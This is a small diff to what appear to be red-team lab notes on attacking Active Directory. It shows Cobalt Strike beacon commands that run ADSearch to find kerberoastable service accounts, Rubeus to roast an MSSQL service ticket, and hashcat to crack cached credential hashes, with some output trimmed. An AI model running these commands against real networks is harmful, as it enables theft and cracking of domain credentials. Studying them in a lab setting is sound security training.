@@ -65,12 +65,11 @@ PS C:\Tools\hashcat> .\hashcat.exe -a 0 -m 2100 .\mscachev2.hash .\example.dict 
 ```powershell
 beacon> execute-assembly C:\Tools\ADSearch\ADSearch\bin\Release\ADSearch.exe -s "(&(samAccountType=805306368)(servicePrincipalName=*)(!samAccountName=krbtgt)(!(UserAccountControl:1.2.840.113556.1.4.803:=2)))" --attributes cn,samaccountname,serviceprincipalname
             
-[*] LDAP://DC=contoso,DC=com
-[*] CUSTOM SEARCH: 
+[...]
 [*] TOTAL NUMBER OF SEARCH RESULTS: 1
 	[+] cn                   : MSSQL Service
 	[+] samaccountname       : mssql_svc
-	[+] serviceprincipalname : MSSQLSvc/lon-sql-1.contoso.com:1433
+[...]
 
 beacon> execute-assembly C:\Tools\Rubeus\Rubeus\bin\Release\Rubeus.exe asreproast /spn:MSSQLSvc/lon-sql-1.contoso.com:1433 /format:hashcat /nowrap
 
